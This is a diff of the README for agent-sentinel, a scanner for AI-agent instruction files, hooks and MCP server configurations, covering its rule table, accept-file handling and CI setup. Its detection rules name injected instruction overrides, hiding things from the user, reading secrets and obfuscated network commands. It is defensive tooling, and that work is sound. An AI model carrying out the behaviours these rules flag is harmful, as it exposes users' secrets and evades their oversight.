+| `file.not-read` | low | An agent file in a format this check does not know (the last row of the table above). It says only that the file is there and was not read: read it yourself. |
+| `command.network`, `command.install`, `command.secret_read`, `command.config_write` | medium | What the [command reader](#command-rules) finds in such a command. |
+| `command.obfuscation`, `command.encoded_host` | high | The command hides what it runs, or names a host that looks like it carries data. |
+| `command.unreadable` | medium | The command cannot be read with certainty, so what it does is not known. A command that starts with a variable is one. |
+| `mcp.malicious-package` | high | A server is started from a package the [advisory list](#known-bad-packages) has as malware. |
+| `mcp.vulnerable-package`, `mcp.typosquat`, `mcp.unpinned-package`, `mcp.risky-launch` | medium | What `doctor`'s [launch check](#the-launch-check) says about the entry, from the same functions. |
+| `mcp.runs-program` | medium | The entry is started from a program or script of the repository itself: `./tools/server.sh`, `python tools/server.py`, `bash tools/setup.sh`, `node ./x.js`, `uv run server.py`. It runs when the agent starts, and this check does not read it. Every server entry runs a program; this rule is for the ones whose code is in the repository being checked, because a package is judged by its name and version and nothing else here says anything about a repository's own script. A program found on `PATH` or named by a full path is not reported. |
+| `mcp.secret-in-file` | medium | An entry's `env` or `headers` names a secret, or an argument holds one. The value is never printed. A value that is only a reference the client fills in (`${VAR}`, `${env:VAR}`, `${input:name}`, and `Bearer ` before one) is no secret and is not reported; a reference beside other text, or with a default (`${VAR:-text}`), still is. |
+| `mcp.remote-server`, `mcp.unusable-entry` | low | A remote URL, which the proxy cannot stand in front of; an entry with no usable command. |
+
+A hook is not wrong in itself. The finding is there so that a person reads the command once, before the agent's host runs it. Hooks are read in the shapes the hosts document: an event's list of handlers, or of groups with a `matcher` and their own `hooks`. Hooks in any other shape make the file "not checked", and the command ends with 2: a shape this check does not know is never counted as clean.
+
+**Exit codes**, as `scan` has them: 0 when nothing is found, 1 when something is, 2 when an agent file or folder could not be checked or the options are wrong. With `--fail-on LEVEL`, 1 only for a finding at or above the level. `--format json` prints `verdict`, `findings` (one record each: `rule`, `level`, `message`, `file`, `line`, `accepted`, `accepted_for`), `files` (each with its `kind` and `sha256`), `not_checked`, `not_entered`, `accept_file`, `accept_file_in_folder`, `accepted_count`, `accepted_by_own_file` and `note`. `--format sarif` prints a SARIF log for code scanning, see [In CI](#in-ci-sarif-and-a-github-action).
+
+**Bounds.** It never runs what it finds, looks nothing up on the network, and needs no git. **What it did not read is never clean.** It follows no link out of the folder: a link to a file inside it is read, and a link to a folder is not entered. A link that stands where agent files are, or is itself named like an agent folder or a folder on the way to one (`.claude`, `.github`, `.cursor`), is listed under "Not checked", because the agent's host reads through it and this check did not. By design it does not enter folders named `.git`, `.hg`, `.svn`, `.jj`, `node_modules` or `site-packages`: an `AGENTS.md` or a skill in an installed package is not checked. It names each such folder and counts them in the summary line, and it enters one all the same where agent files are (`.claude/commands/node_modules/`, a `node_modules` inside a skill). Nothing a folder holds keeps the scan out of it: a virtual environment is entered like any folder, and only its `site-packages` is not. It reads at most 2,000 agent files of at most 1 MiB each and 32 MiB together, and looks at no more than 500,000 folder entries, 40 folders deep. An agent file it did not check (too large, not strict JSON, a link out of the folder, past a limit) is listed under "Not checked", and the command then ends with 2: a file nobody checked is never counted as clean. `.vscode/mcp.json` alone may have comments and trailing commas, as VS Code writes it; every other file is strict JSON. A `//` comment there that holds a character only some readers take for the end of a line (U+2028, U+2029, NEL, a vertical tab, a form feed, a carriage return with no line feed) makes the file unreadable, for `doctor` too: what follows it would be a server entry to one reader and a comment to another. Only a file beside a skill that starts like a binary file (an image, an archive) is counted and not read.
+
+### Accepting a finding
+
+Documentation that quotes an attack is reported like an attack. That is the known false positive. An instruction file also gives orders by its nature, and the rules were written for text that should give none: a harmless "Do not tell the user to run the migrations by hand" reads as `text.hide_from_user`, and "Do not read `.env.production`" as `text.sensitive_file_read`. To accept a finding you have read, name it in `.agent-sentinel-accept.json` at the top of the scanned folder:
+
+```json
+{
+  "version": 1,
+  "accepted": [
+    {"rule": "text.instruction_override", "file": "docs/AGENTS.md",
+     "sha256": "9f2c...64 hexadecimal digits", "reason": "the guide quotes an attack as an example"}
+  ]
+}
+```
+
+- An entry names one rule and one file, exactly as the output prints them. There are no wildcards and at most 1,000 entries.
+- With `sha256` the entry holds only while the file has exactly that content, so a later change to the file is reported again. `--format json` gives each file's `sha256`. Without it the entry holds for any content, and the output says `accepted for any content`.
+- An accepted finding is never dropped. It is still printed, marked `accepted`, and counted in the summary line. An entry that accepts nothing is named too.
+- There is no marker a file can carry to accept its own findings. The accept file is one place to review, and it must be a plain file, not a link. `--accept-file FILE` reads another file instead.
+- **The accept file is the repository's own, so a pass by it says so.** Whoever can change the repository can change the file. When findings were accepted, the result line reads `Result: passed, with 2 finding(s) accepted by the repository's own .agent-sentinel-accept.json`, `--format json` has the number under `accepted_by_own_file`, and a SARIF log has it under `acceptedByOwnFile` and in a note. An `--accept-file` from outside the scanned folder is named without "the repository's own"; one inside it is still the repository's own.
+- **`--no-accept` reads no accept file.** Use it to check a change somebody else wrote, such as a pull request or a repository you have just cloned: every finding then counts, whatever the repository says about itself. The [GitHub Action](#the-github-action) does so by default.
+- A mistake in the file (an unknown key, a rule id that no rule has, a wildcard) is an error: the command ends with 2 and accepts nothing.
+
+### With pre-commit
+
+The repository has a [pre-commit](https://pre-commit.com) hook that runs `agent-sentinel scan-repo` on the repository before each commit. In your `.pre-commit-config.yaml`:
+
+```yaml
+repos:
+  - repo: https://github.com/FarooqAzamdogar/agent-sentinel
+    rev: <40-character commit id>  # a full commit id you have looked at, never a branch
+    hooks:
+      - id: agent-sentinel-scan-repo
+        args: [--fail-on, medium]   # optional
+```
+
+Pin `rev` to a full commit id. A tag or a branch can be moved to other code, and pre-commit installs and runs what `rev` names. The hook takes no file names: it reads the whole working folder, not only what is staged, so it also sees agent files that git ignores. **This entry is new and has not been run under pre-commit yet**: a test holds the hook file to the fields pre-commit's documentation requires, and nothing more.
+
+## In CI: SARIF and a GitHub Action
+
+`doctor`, `inspect`, `scan` and `scan-repo` take `--format sarif` and print one [SARIF 2.1.0](https://docs.oasis-open.org/sarif/sarif/v2.1.0/sarif-v2.1.0.html) log, the format that GitHub's code scanning reads. With it the findings show in a repository's Security tab and on its pull requests:
+
+```bash
+agent-sentinel scan-repo --fail-on medium --format sarif > scan-repo.sarif
+agent-sentinel doctor --config .mcp.json --format sarif > doctor.sarif
+agent-sentinel scan --fail-on high --format sarif AGENTS.md docs/*.md > scan.sarif
+```
+
+The exit codes are those of the other formats. What a log holds:
+
+| | Results | Rule id | Level | File and line |
+|---|---|---|---|---|
+| `scan-repo` | one for each finding, the accepted ones too: an accepted finding has a `suppressions` entry (kind `external`, status `accepted`) that says so | the ids of [its table](#checking-a-repositorys-agent-files), such as `text.instruction_override`, `hook.runs-program`, `mcp.unpinned-package` | high: `error`, medium: `warning`, low: `note` | the agent file, and the line when the scan knows it. A file that was not checked is a notification of the run, not a result |
+| `doctor` | one for each `[fail]` and `[warn]` line; `[ok]` and `[info]` lines are not findings | one of `doctor.*` and `launch.*`, such as `doctor.server-unprotected`, `doctor.server-broken`, `doctor.secret-in-config`, `launch.unpinned-package`, `launch.malware` | fail: `error`, warn: `warning` | the configuration, policy or baseline file; for a server, the line its entry begins at, when the name is written once in the file |
+| `scan` | one for each finding | the detector's rule, such as `instruction_override` | high: `error`, medium: `warning`, low: `note` | the scanned file; no line, the detector knows none |
+| `inspect` | one for each tool or instruction the proxy removes, a refused or unreadable list, and each launch warning | `inspect.*` and `launch.*` | removed: `error`, the rest `warning` | none: a server is not a file |
+
+Things to know:
+
+- **A file is named only when it is inside the folder the command runs in**, as a path from that folder with forward slashes. Run the command at the repository's root. A file elsewhere is named in the result without a place in the repository, and GitHub shows only results that have one. So `inspect`'s log, and `doctor`'s lines about the control plane and Claude Code's settings, do not show on GitHub.
+- **Text is cleaned before it enters the log.** A server's name, a command and a file's content can be written by an attacker: they are made printable, secrets are masked as in the other formats and once more by their built-in formats, and the home folder is written as `~`.
+- **A log holds at most 5,000 results** (the number GitHub shows), the gravest first, and 1,000 characters of a message. When results were left out, the log says how many under `invocations`.
+- **`doctor` in CI judges the configuration as the runner sees it.** A wrapped entry that names a policy in your home folder is "broken" there, because that file is not on the runner. What CI answers well is whether a project's `.mcp.json` starts a server without the proxy, from an unpinned or known-bad package, with a risky command or with a secret written in the file.
+
+### The GitHub Action
+
+The repository is also a GitHub Action that runs `scan-repo`, `doctor` or `scan` on the checked-out repository and uploads the log. **It is new in 0.8.0 and has not run on GitHub yet**: it was written from GitHub's documentation and is tested here against stand-ins. Read [action.yml](https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/action.yml) before you use it, and pin it to a full commit id (the 40 characters `git rev-parse HEAD` prints for the release you reviewed), never to a branch or a tag, which can move:
+
+```yaml
+name: agent-sentinel
+on: [push, pull_request]
+permissions:
+  contents: read
+jobs:
+  scan-repo:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      security-events: write   # for the upload only; not needed with `upload: false`
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+      - uses: FarooqAzamdogar/agent-sentinel@FULL_COMMIT_ID
+        with:
+          command: scan-repo
+```
+
+| Input | Default | Meaning |
+|---|---|---|
+| `command` | `scan-repo` | `scan-repo`, `doctor` or `scan`. `scan-repo` is the default because it needs no list of files and has something to read in any repository that has agent files; `doctor` stops when the repository has no MCP configuration. `inspect` starts the server it is given, so the action does not offer it. |
+| `files` | for `doctor`: `.mcp.json`, `.vscode/mcp.json` and `.cursor/mcp.json`, where they exist | The files, one per line: configurations for `doctor`, text files for `scan` (required there). `scan-repo` finds its files itself and takes none. |
+| `fail-on` | any finding | `scan-repo` and `scan`: `low`, `medium` or `high`. |
+| `policy` | none | `scan` only: a policy file whose `injection.block_severity` judges the findings. Not together with `fail-on`. |
+| `accept-file` | none | `scan-repo` only: the file that names accepted findings. Empty: none is read, and the repository's own `.agent-sentinel-accept.json` is ignored (`--no-accept`). See "Accepted findings" below. |
+| `fail-on-findings` | `true` | Whether the job fails when something is found (exit code 1). An error (exit code 2) always fails it. |
+| `upload` | `true` | Whether the log is uploaded to code scanning. |
+| `token` | the job's token | The token for the upload. |
+| `python-version` | `3.13` | The Python that `actions/setup-python` installs. Empty: the `python` on `PATH` is used (3.10 or newer). |
+
+Its outputs are `sarif-file`, the path of the log, and `exit-code`.
+
+- **Nothing is installed.** agent-sentinel runs from the action's own checked-out copy, which is the commit you pinned: no `pip`, nothing from PyPI, no network before the upload. Python is started with `-I`, so that it takes no module from the repository being checked.
+- **Least permissions.** The job needs `contents: read` to check the repository out, and `security-events: write` for the upload. The step that reads the repository gets no token; the token goes to the upload step alone, which reads only the log. The upload is one request to GitHub's own API, so the action uses no third-party action but `actions/setup-python`, pinned to the commit this repository's own tests use. GitHub's page on uploading says of its own upload action that a private repository's workflow also needs `actions: read`; whether this action's one request needs it there is not known until it has run.
+- **Pull requests from forks.** Their token cannot write, so GitHub refuses the upload and the step fails with a line that says so. Use `upload: false` there and read the step's log, or upload `sarif-file` from a workflow of your own. With `upload: false` the step prints each finding in its log (level, rule, file and line, message; at most 200). With the upload it prints only the counts, because the log of a public repository's run is public and its code scanning alerts are not. What could not be checked is named in the log either way, before the step fails.
+- **Accepted findings.** The action does not read the checked-out repository's own `.agent-sentinel-accept.json`: in a pull request that file is the pull request's, and a change could accept its own findings with it. To accept findings in CI, give the action a file the pull request cannot write, for example the base branch's copy, checked out into another folder:
+
+  ```yaml
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          ref: ${{ github.event.pull_request.base.sha || github.sha }}
+          path: base
+          sparse-checkout: .agent-sentinel-accept.json
+          sparse-checkout-cone-mode: false
+          persist-credentials: false
+      - uses: FarooqAzamdogar/agent-sentinel@FULL_COMMIT_ID
+        with:
+          command: scan-repo
+          accept-file: base/.agent-sentinel-accept.json
+  ```
+
+  Check the pull request itself out into the workspace as before, and the base into `base`; `scan-repo` then also reads the agent files under `base/`, which are the base branch's own. An entry with `sha256` stops holding when the pull request changes the file it names. A path inside the pull request's own checkout (`accept-file: .agent-sentinel-accept.json`) is taken as you wrote it, and means what the default avoids: the pull request accepts for itself. The result line and the log's `acceptedByOwnFile` then say so. That example has not run on GitHub either.
+- **What is uploaded where.** The log is sent with the commit and the reference GitHub gives the run: a push's results show in the Security tab for its branch, a pull request's in the pull request's check. GitHub answers 202 when it takes a log, and reads it afterwards: the step cannot say what GitHub then made of it. With `scan-repo`, an agent file that could not be checked ends the step with an error and nothing is uploaded.
+- **Inputs are passed through environment variables**, never written into a shell line. Do not build `files` from text a pull request controls (a title, a branch name).
 
 ## What the proxy does with each MCP message
 
@@ -1876,6 +2246,7 @@ One JSON object per line. For example, a blocked call (the two hashes are shorte
 | `policy` | On a `block` or `would_block`: the first 12 hex characters of the SHA-256 of the policy file that decided, so you can tell which version of the policy refused a call. Absent for a policy built in code. |
 | `approval` | On a refused ask: `refused` (the person or program asked said no, or did not answer in time, or the client withdrew the call after its question was shown), `refused (repeat)` (refused without asking, by [approval memory](#approval-memory)) or `unavailable` (nobody could be asked: no approver could ask, the approver failed, the call could not be shown or could not wait, its turn to be asked about did not come in time, the client withdrew it before its question was shown, or the Claude Code hook ran in a mode that shows no prompt). Only `refused` is remembered by approval memory, and not when it was the client that withdrew the call; `unavailable` gives the call's session-limit counts back. |
 | `approver` | On an `approval` record of the proxy: which approver the question went to, `dialog`, `command` or `elicitation`. Absent when it went to none: nobody could be asked, or the client withdrew the call. |
+| `answer_seconds` | On an `approval` record of the proxy, since 0.8.0: how long the approver took to answer, in seconds to the millisecond, counted from when the question was put to it. Absent when no answer of the approver's came (the time ran out, it failed, nobody was asked). It decides nothing; `report` counts the approvals that came in under 3 seconds. |
 | `call_digest` | On the two records of a call that waits for a person (the `call` record with action `ask`, and the `approval` record): the digest of that call, as the proxy's question shows it. The first 16 hex characters of the SHA-256 of the tool's name and the arguments: see [Asking a person](#asking-a-person-approval). |
 | `mcp_source` | Hook mode, on the records of an MCP tool's call and output: where Claude Code says the tool's server is configured (`user`, `project`, `plugin` ...), `(none)` when it named no source (Claude Code older than v2.1.274), or `(unreadable)`. See [Where an MCP server comes from](#where-an-mcp-server-comes-from). |
 | `hook_event`, `command_name`, `command_source`, `invoked_by` | Hook mode, on the records of a shell command that a skill or a command ran while it loaded: `hook_event` is `PreSkillShellCommand`, and the others say which skill or command it was, where that comes from and who invoked it, as Claude Code names them. |
@@ -2322,7 +2693,7 @@ See [CONTRIBUTING.md](https://github.com/FarooqAzamdogar/agent-sentinel/blob/mai
 python -m unittest discover tests -v
 ```
 
-There are about 4,000 tests. They need nothing but Python and take about ten minutes on a current machine, longer on a hosted runner. The tests for the Linux and macOS sandboxes and for file permissions skip themselves on other systems.
+There are about 4,550 tests. They need nothing but Python and take about ten minutes on a current machine, longer on a hosted runner. The tests for the Linux and macOS sandboxes and for file permissions skip themselves on other systems.
 
 ## Ideas for what to build next
 
@@ -2334,7 +2705,7 @@ There are about 4,000 tests. They need nothing but Python and take about ten min
 - A `session_end` record and the scanning of streamed output in hook mode, where Claude Code's hooks allow it.
 - An advisory list that can be updated between releases.
 - HTTP transport for the proxy.
-- Hooks for more clients (Codex, Cursor, VS Code).
+- Hooks for more clients (Cursor, VS Code).
 - An optional model-based injection classifier next to the pattern rules.
 
 ## License
